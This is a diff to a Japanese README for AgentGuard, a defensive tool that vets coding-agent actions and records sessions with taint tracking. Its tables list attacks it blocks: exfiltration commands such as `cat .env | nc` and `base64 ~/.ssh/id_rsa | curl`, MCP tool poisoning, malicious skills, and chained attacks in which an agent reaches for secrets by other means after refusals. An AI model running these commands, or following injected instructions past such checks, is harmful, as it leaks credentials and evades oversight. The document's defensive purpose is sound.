@@ -6,7 +6,7 @@ Claude Code / Codex / Antigravity などの Coding Agent における外部接�
 
 ## 1. 代表ユースケース一覧（異常系 / 正常系 / 制御系）
 
-AgentGuard は 5 段階の判定モデル（`ALLOW` / `MASK` / `SKIP` / `ASK` / `DENY`）で動作し、**全 63 ケースの自動評価スイート**で継続検証しています。
+AgentGuard は 5 段階の判定モデル（`ALLOW` / `MASK` / `SKIP` / `ASK` / `DENY`）とセッション単位の Taint（汚染）追跡で動作し、**全 69 ケース（異常系 43 / 正常系 24 / 制御系 2）の自動評価スイート**で継続検証しています。
 
 ### 異常系ユースケース（検知・遮断・承認・マスク）
 
@@ -20,6 +20,10 @@ AgentGuard は 5 段階の判定モデル（`ALLOW` / `MASK` / `SKIP` / `ASK` / 
 | **悪意ある Skills** | `skill` | `.env` / `~/.aws/credentials` 読込誘導、不可視 Unicode 埋め込み、Base64 難読化 `\| sh`、Lockfile 登録後の改ざん | `scan skill` / `lock verify` で **`DENY`** |
 | **悪意ある MCP サーバー** | `mcp` | Tool Poisoning（`description` に隠し命令）、Rug Pull（実行途中のツール定義改変）、Tool Shadowing（`read_file` 等への偽装）、応答内 PII/PI 混入 | `mcp-proxy` がツール定義を動的除外・遮断し、応答の PII/Secret を **`MASK`** |
 | **悪意ある CLI 外部通信 / SSRF** | `cli` / `egress` | `curl -d @.env`、`env \| curl webhook.site`、`base64 ~/.ssh/id_rsa \| curl`、`ngrok.io`、`cat .env \| nc`、クラウドメタデータ `169.254.169.254`、未知外部ドメイン | 明確な攻撃・拒否ドメイン・SSRF は **`DENY`**、未知外部ドメインは **`ASK`**（承認要求）。`egress-proxy` で実行時通信も強制遮断 |
+| **連鎖攻撃: Lethal Trifecta** | `web`/`mcp` → `tool` → `cli` | 非信頼 Web/MCP 閲覧（汚染）→ `.env` 読込試行 → 許可ドメイン（`api.github.com` 等）への通信 | セッション汚染＋機密試行の複合条件で **`DENY`**（`CHAIN-TRIFECTA-01`）＋同一 `traceId` で連鎖記録 |
+| **連鎖攻撃: 汚染後の永続化書込** | `web`/`mcp` → `tool` | 非信頼コンテンツ閲覧後に `.github/workflows/`、`hooks.json`、`package.json` 等を書き換え | 汚染セッションからの設定/CI 書込を **`ASK` / `DENY`** に格上げ（`CHAIN-TAINT-WRITE-01`） |
+| **連鎖攻撃: 機密ステージング** | `cli` | `cp .env /tmp/notes.txt` や `mv`/`tee` による機密ファイルの別場所退避 | **`DENY`**（`CHAIN-STAGE-01`） |
+| **連鎖攻撃: プロービング回避試行** | `tool` → `cli` | 同一セッション内で `Read .env` → `cat .env` と複数回拒否された後の `python3 -c ...` 等の別手段試行 | 2 回以上の拒否でセッション自動ロックダウン（`locked_down=true`）し、以降の CLI/書込を **`ASK`** へ格上げ（`CHAIN-LOCKDOWN-01`） |
 
 ### 正常系ユースケース（誤検知しない `ALLOW` 保証）
 
@@ -30,6 +34,7 @@ AgentGuard は 5 段階の判定モデル（`ALLOW` / `MASK` / `SKIP` / `ASK` / 
 | **通常開発プロンプト（日英）** | バグ調査依頼、リファクタリング依頼、「SQLインジェクション対策をレビューして」等のセキュリティ議論 | **`ALLOW`** |
 | **通常 CLI / 許可 API** | `git status/diff`, `go test -race`, `pytest`, `npm test`, `docker compose ps`, `gh pr list`, `curl https://api.github.com/...`, `registry.npmjs.org` | **`ALLOW`** |
 | **正常な Skills / MCP** | 通常のコードレビュー Skill、GitHub REST API 参照 Skill、正常なドキュメント検索 MCP | **`ALLOW`** |
+| **正常な複数ステップ開発** | `read_file(src/app.py)` → `git status` → `go test ./...` の連続実行 | 全ステップ **`ALLOW`**（汚染・ロックダウンなし、同一 `traceId` で連結） |
 
 ### 制御系ユースケース（段階導入・運用）
 
@@ -61,10 +66,10 @@ cd pocagentguard
 go build -o bin/agentguard ./cmd/agentguard
 ```
 
-### ステップ 2: ローカル CI で動作確認（全 63 ケース評価）
+### ステップ 2: ローカル CI で動作確認（全 69 ケース評価）
 
 ```bash
-# 機密/個人情報スキャン + go vet + go test -race + ビルド + 仮想環境検証 + 63ケースKPIゲート
+# 機密/個人情報スキャン + go vet + go test -race + ビルド + 仮想環境検証 + 69ケースKPIゲート
 ./scripts/ci.sh
 # または
 make ci
@@ -153,13 +158,17 @@ agentguard telemetry status         # 現在の接続先を確認
 Logs Explorer または `gcloud logging read` で即座に検索・集計できます：
 
 ```text
-# 遮断（DENY）されたイベントのみ抽出
+# 遮断（DENY）されたイベントのみ抽出（エージェント別ラベル付き）
 logName="projects/<PROJECT_ID>/logs/agentguard-audit"
 labels."agentguard.action"="deny"
 
-# Prompt Injection / 悪意ある外部通信の検知一覧
+# 連鎖攻撃でロックダウンされたセッションを抽出（同一 traceId で追跡可能）
 logName="projects/<PROJECT_ID>/logs/agentguard-audit"
-(labels."agentguard.surface"="cli" OR labels."agentguard.surface"="prompt")
+labels."agentguard.session.locked_down"="true"
+
+# 特定エージェント（claude-code / antigravity / codex）の警告以上を抽出
+logName="projects/<PROJECT_ID>/logs/agentguard-audit"
+labels."agentguard.agent.type"="claude-code"
 severity>=WARNING
 ```
 
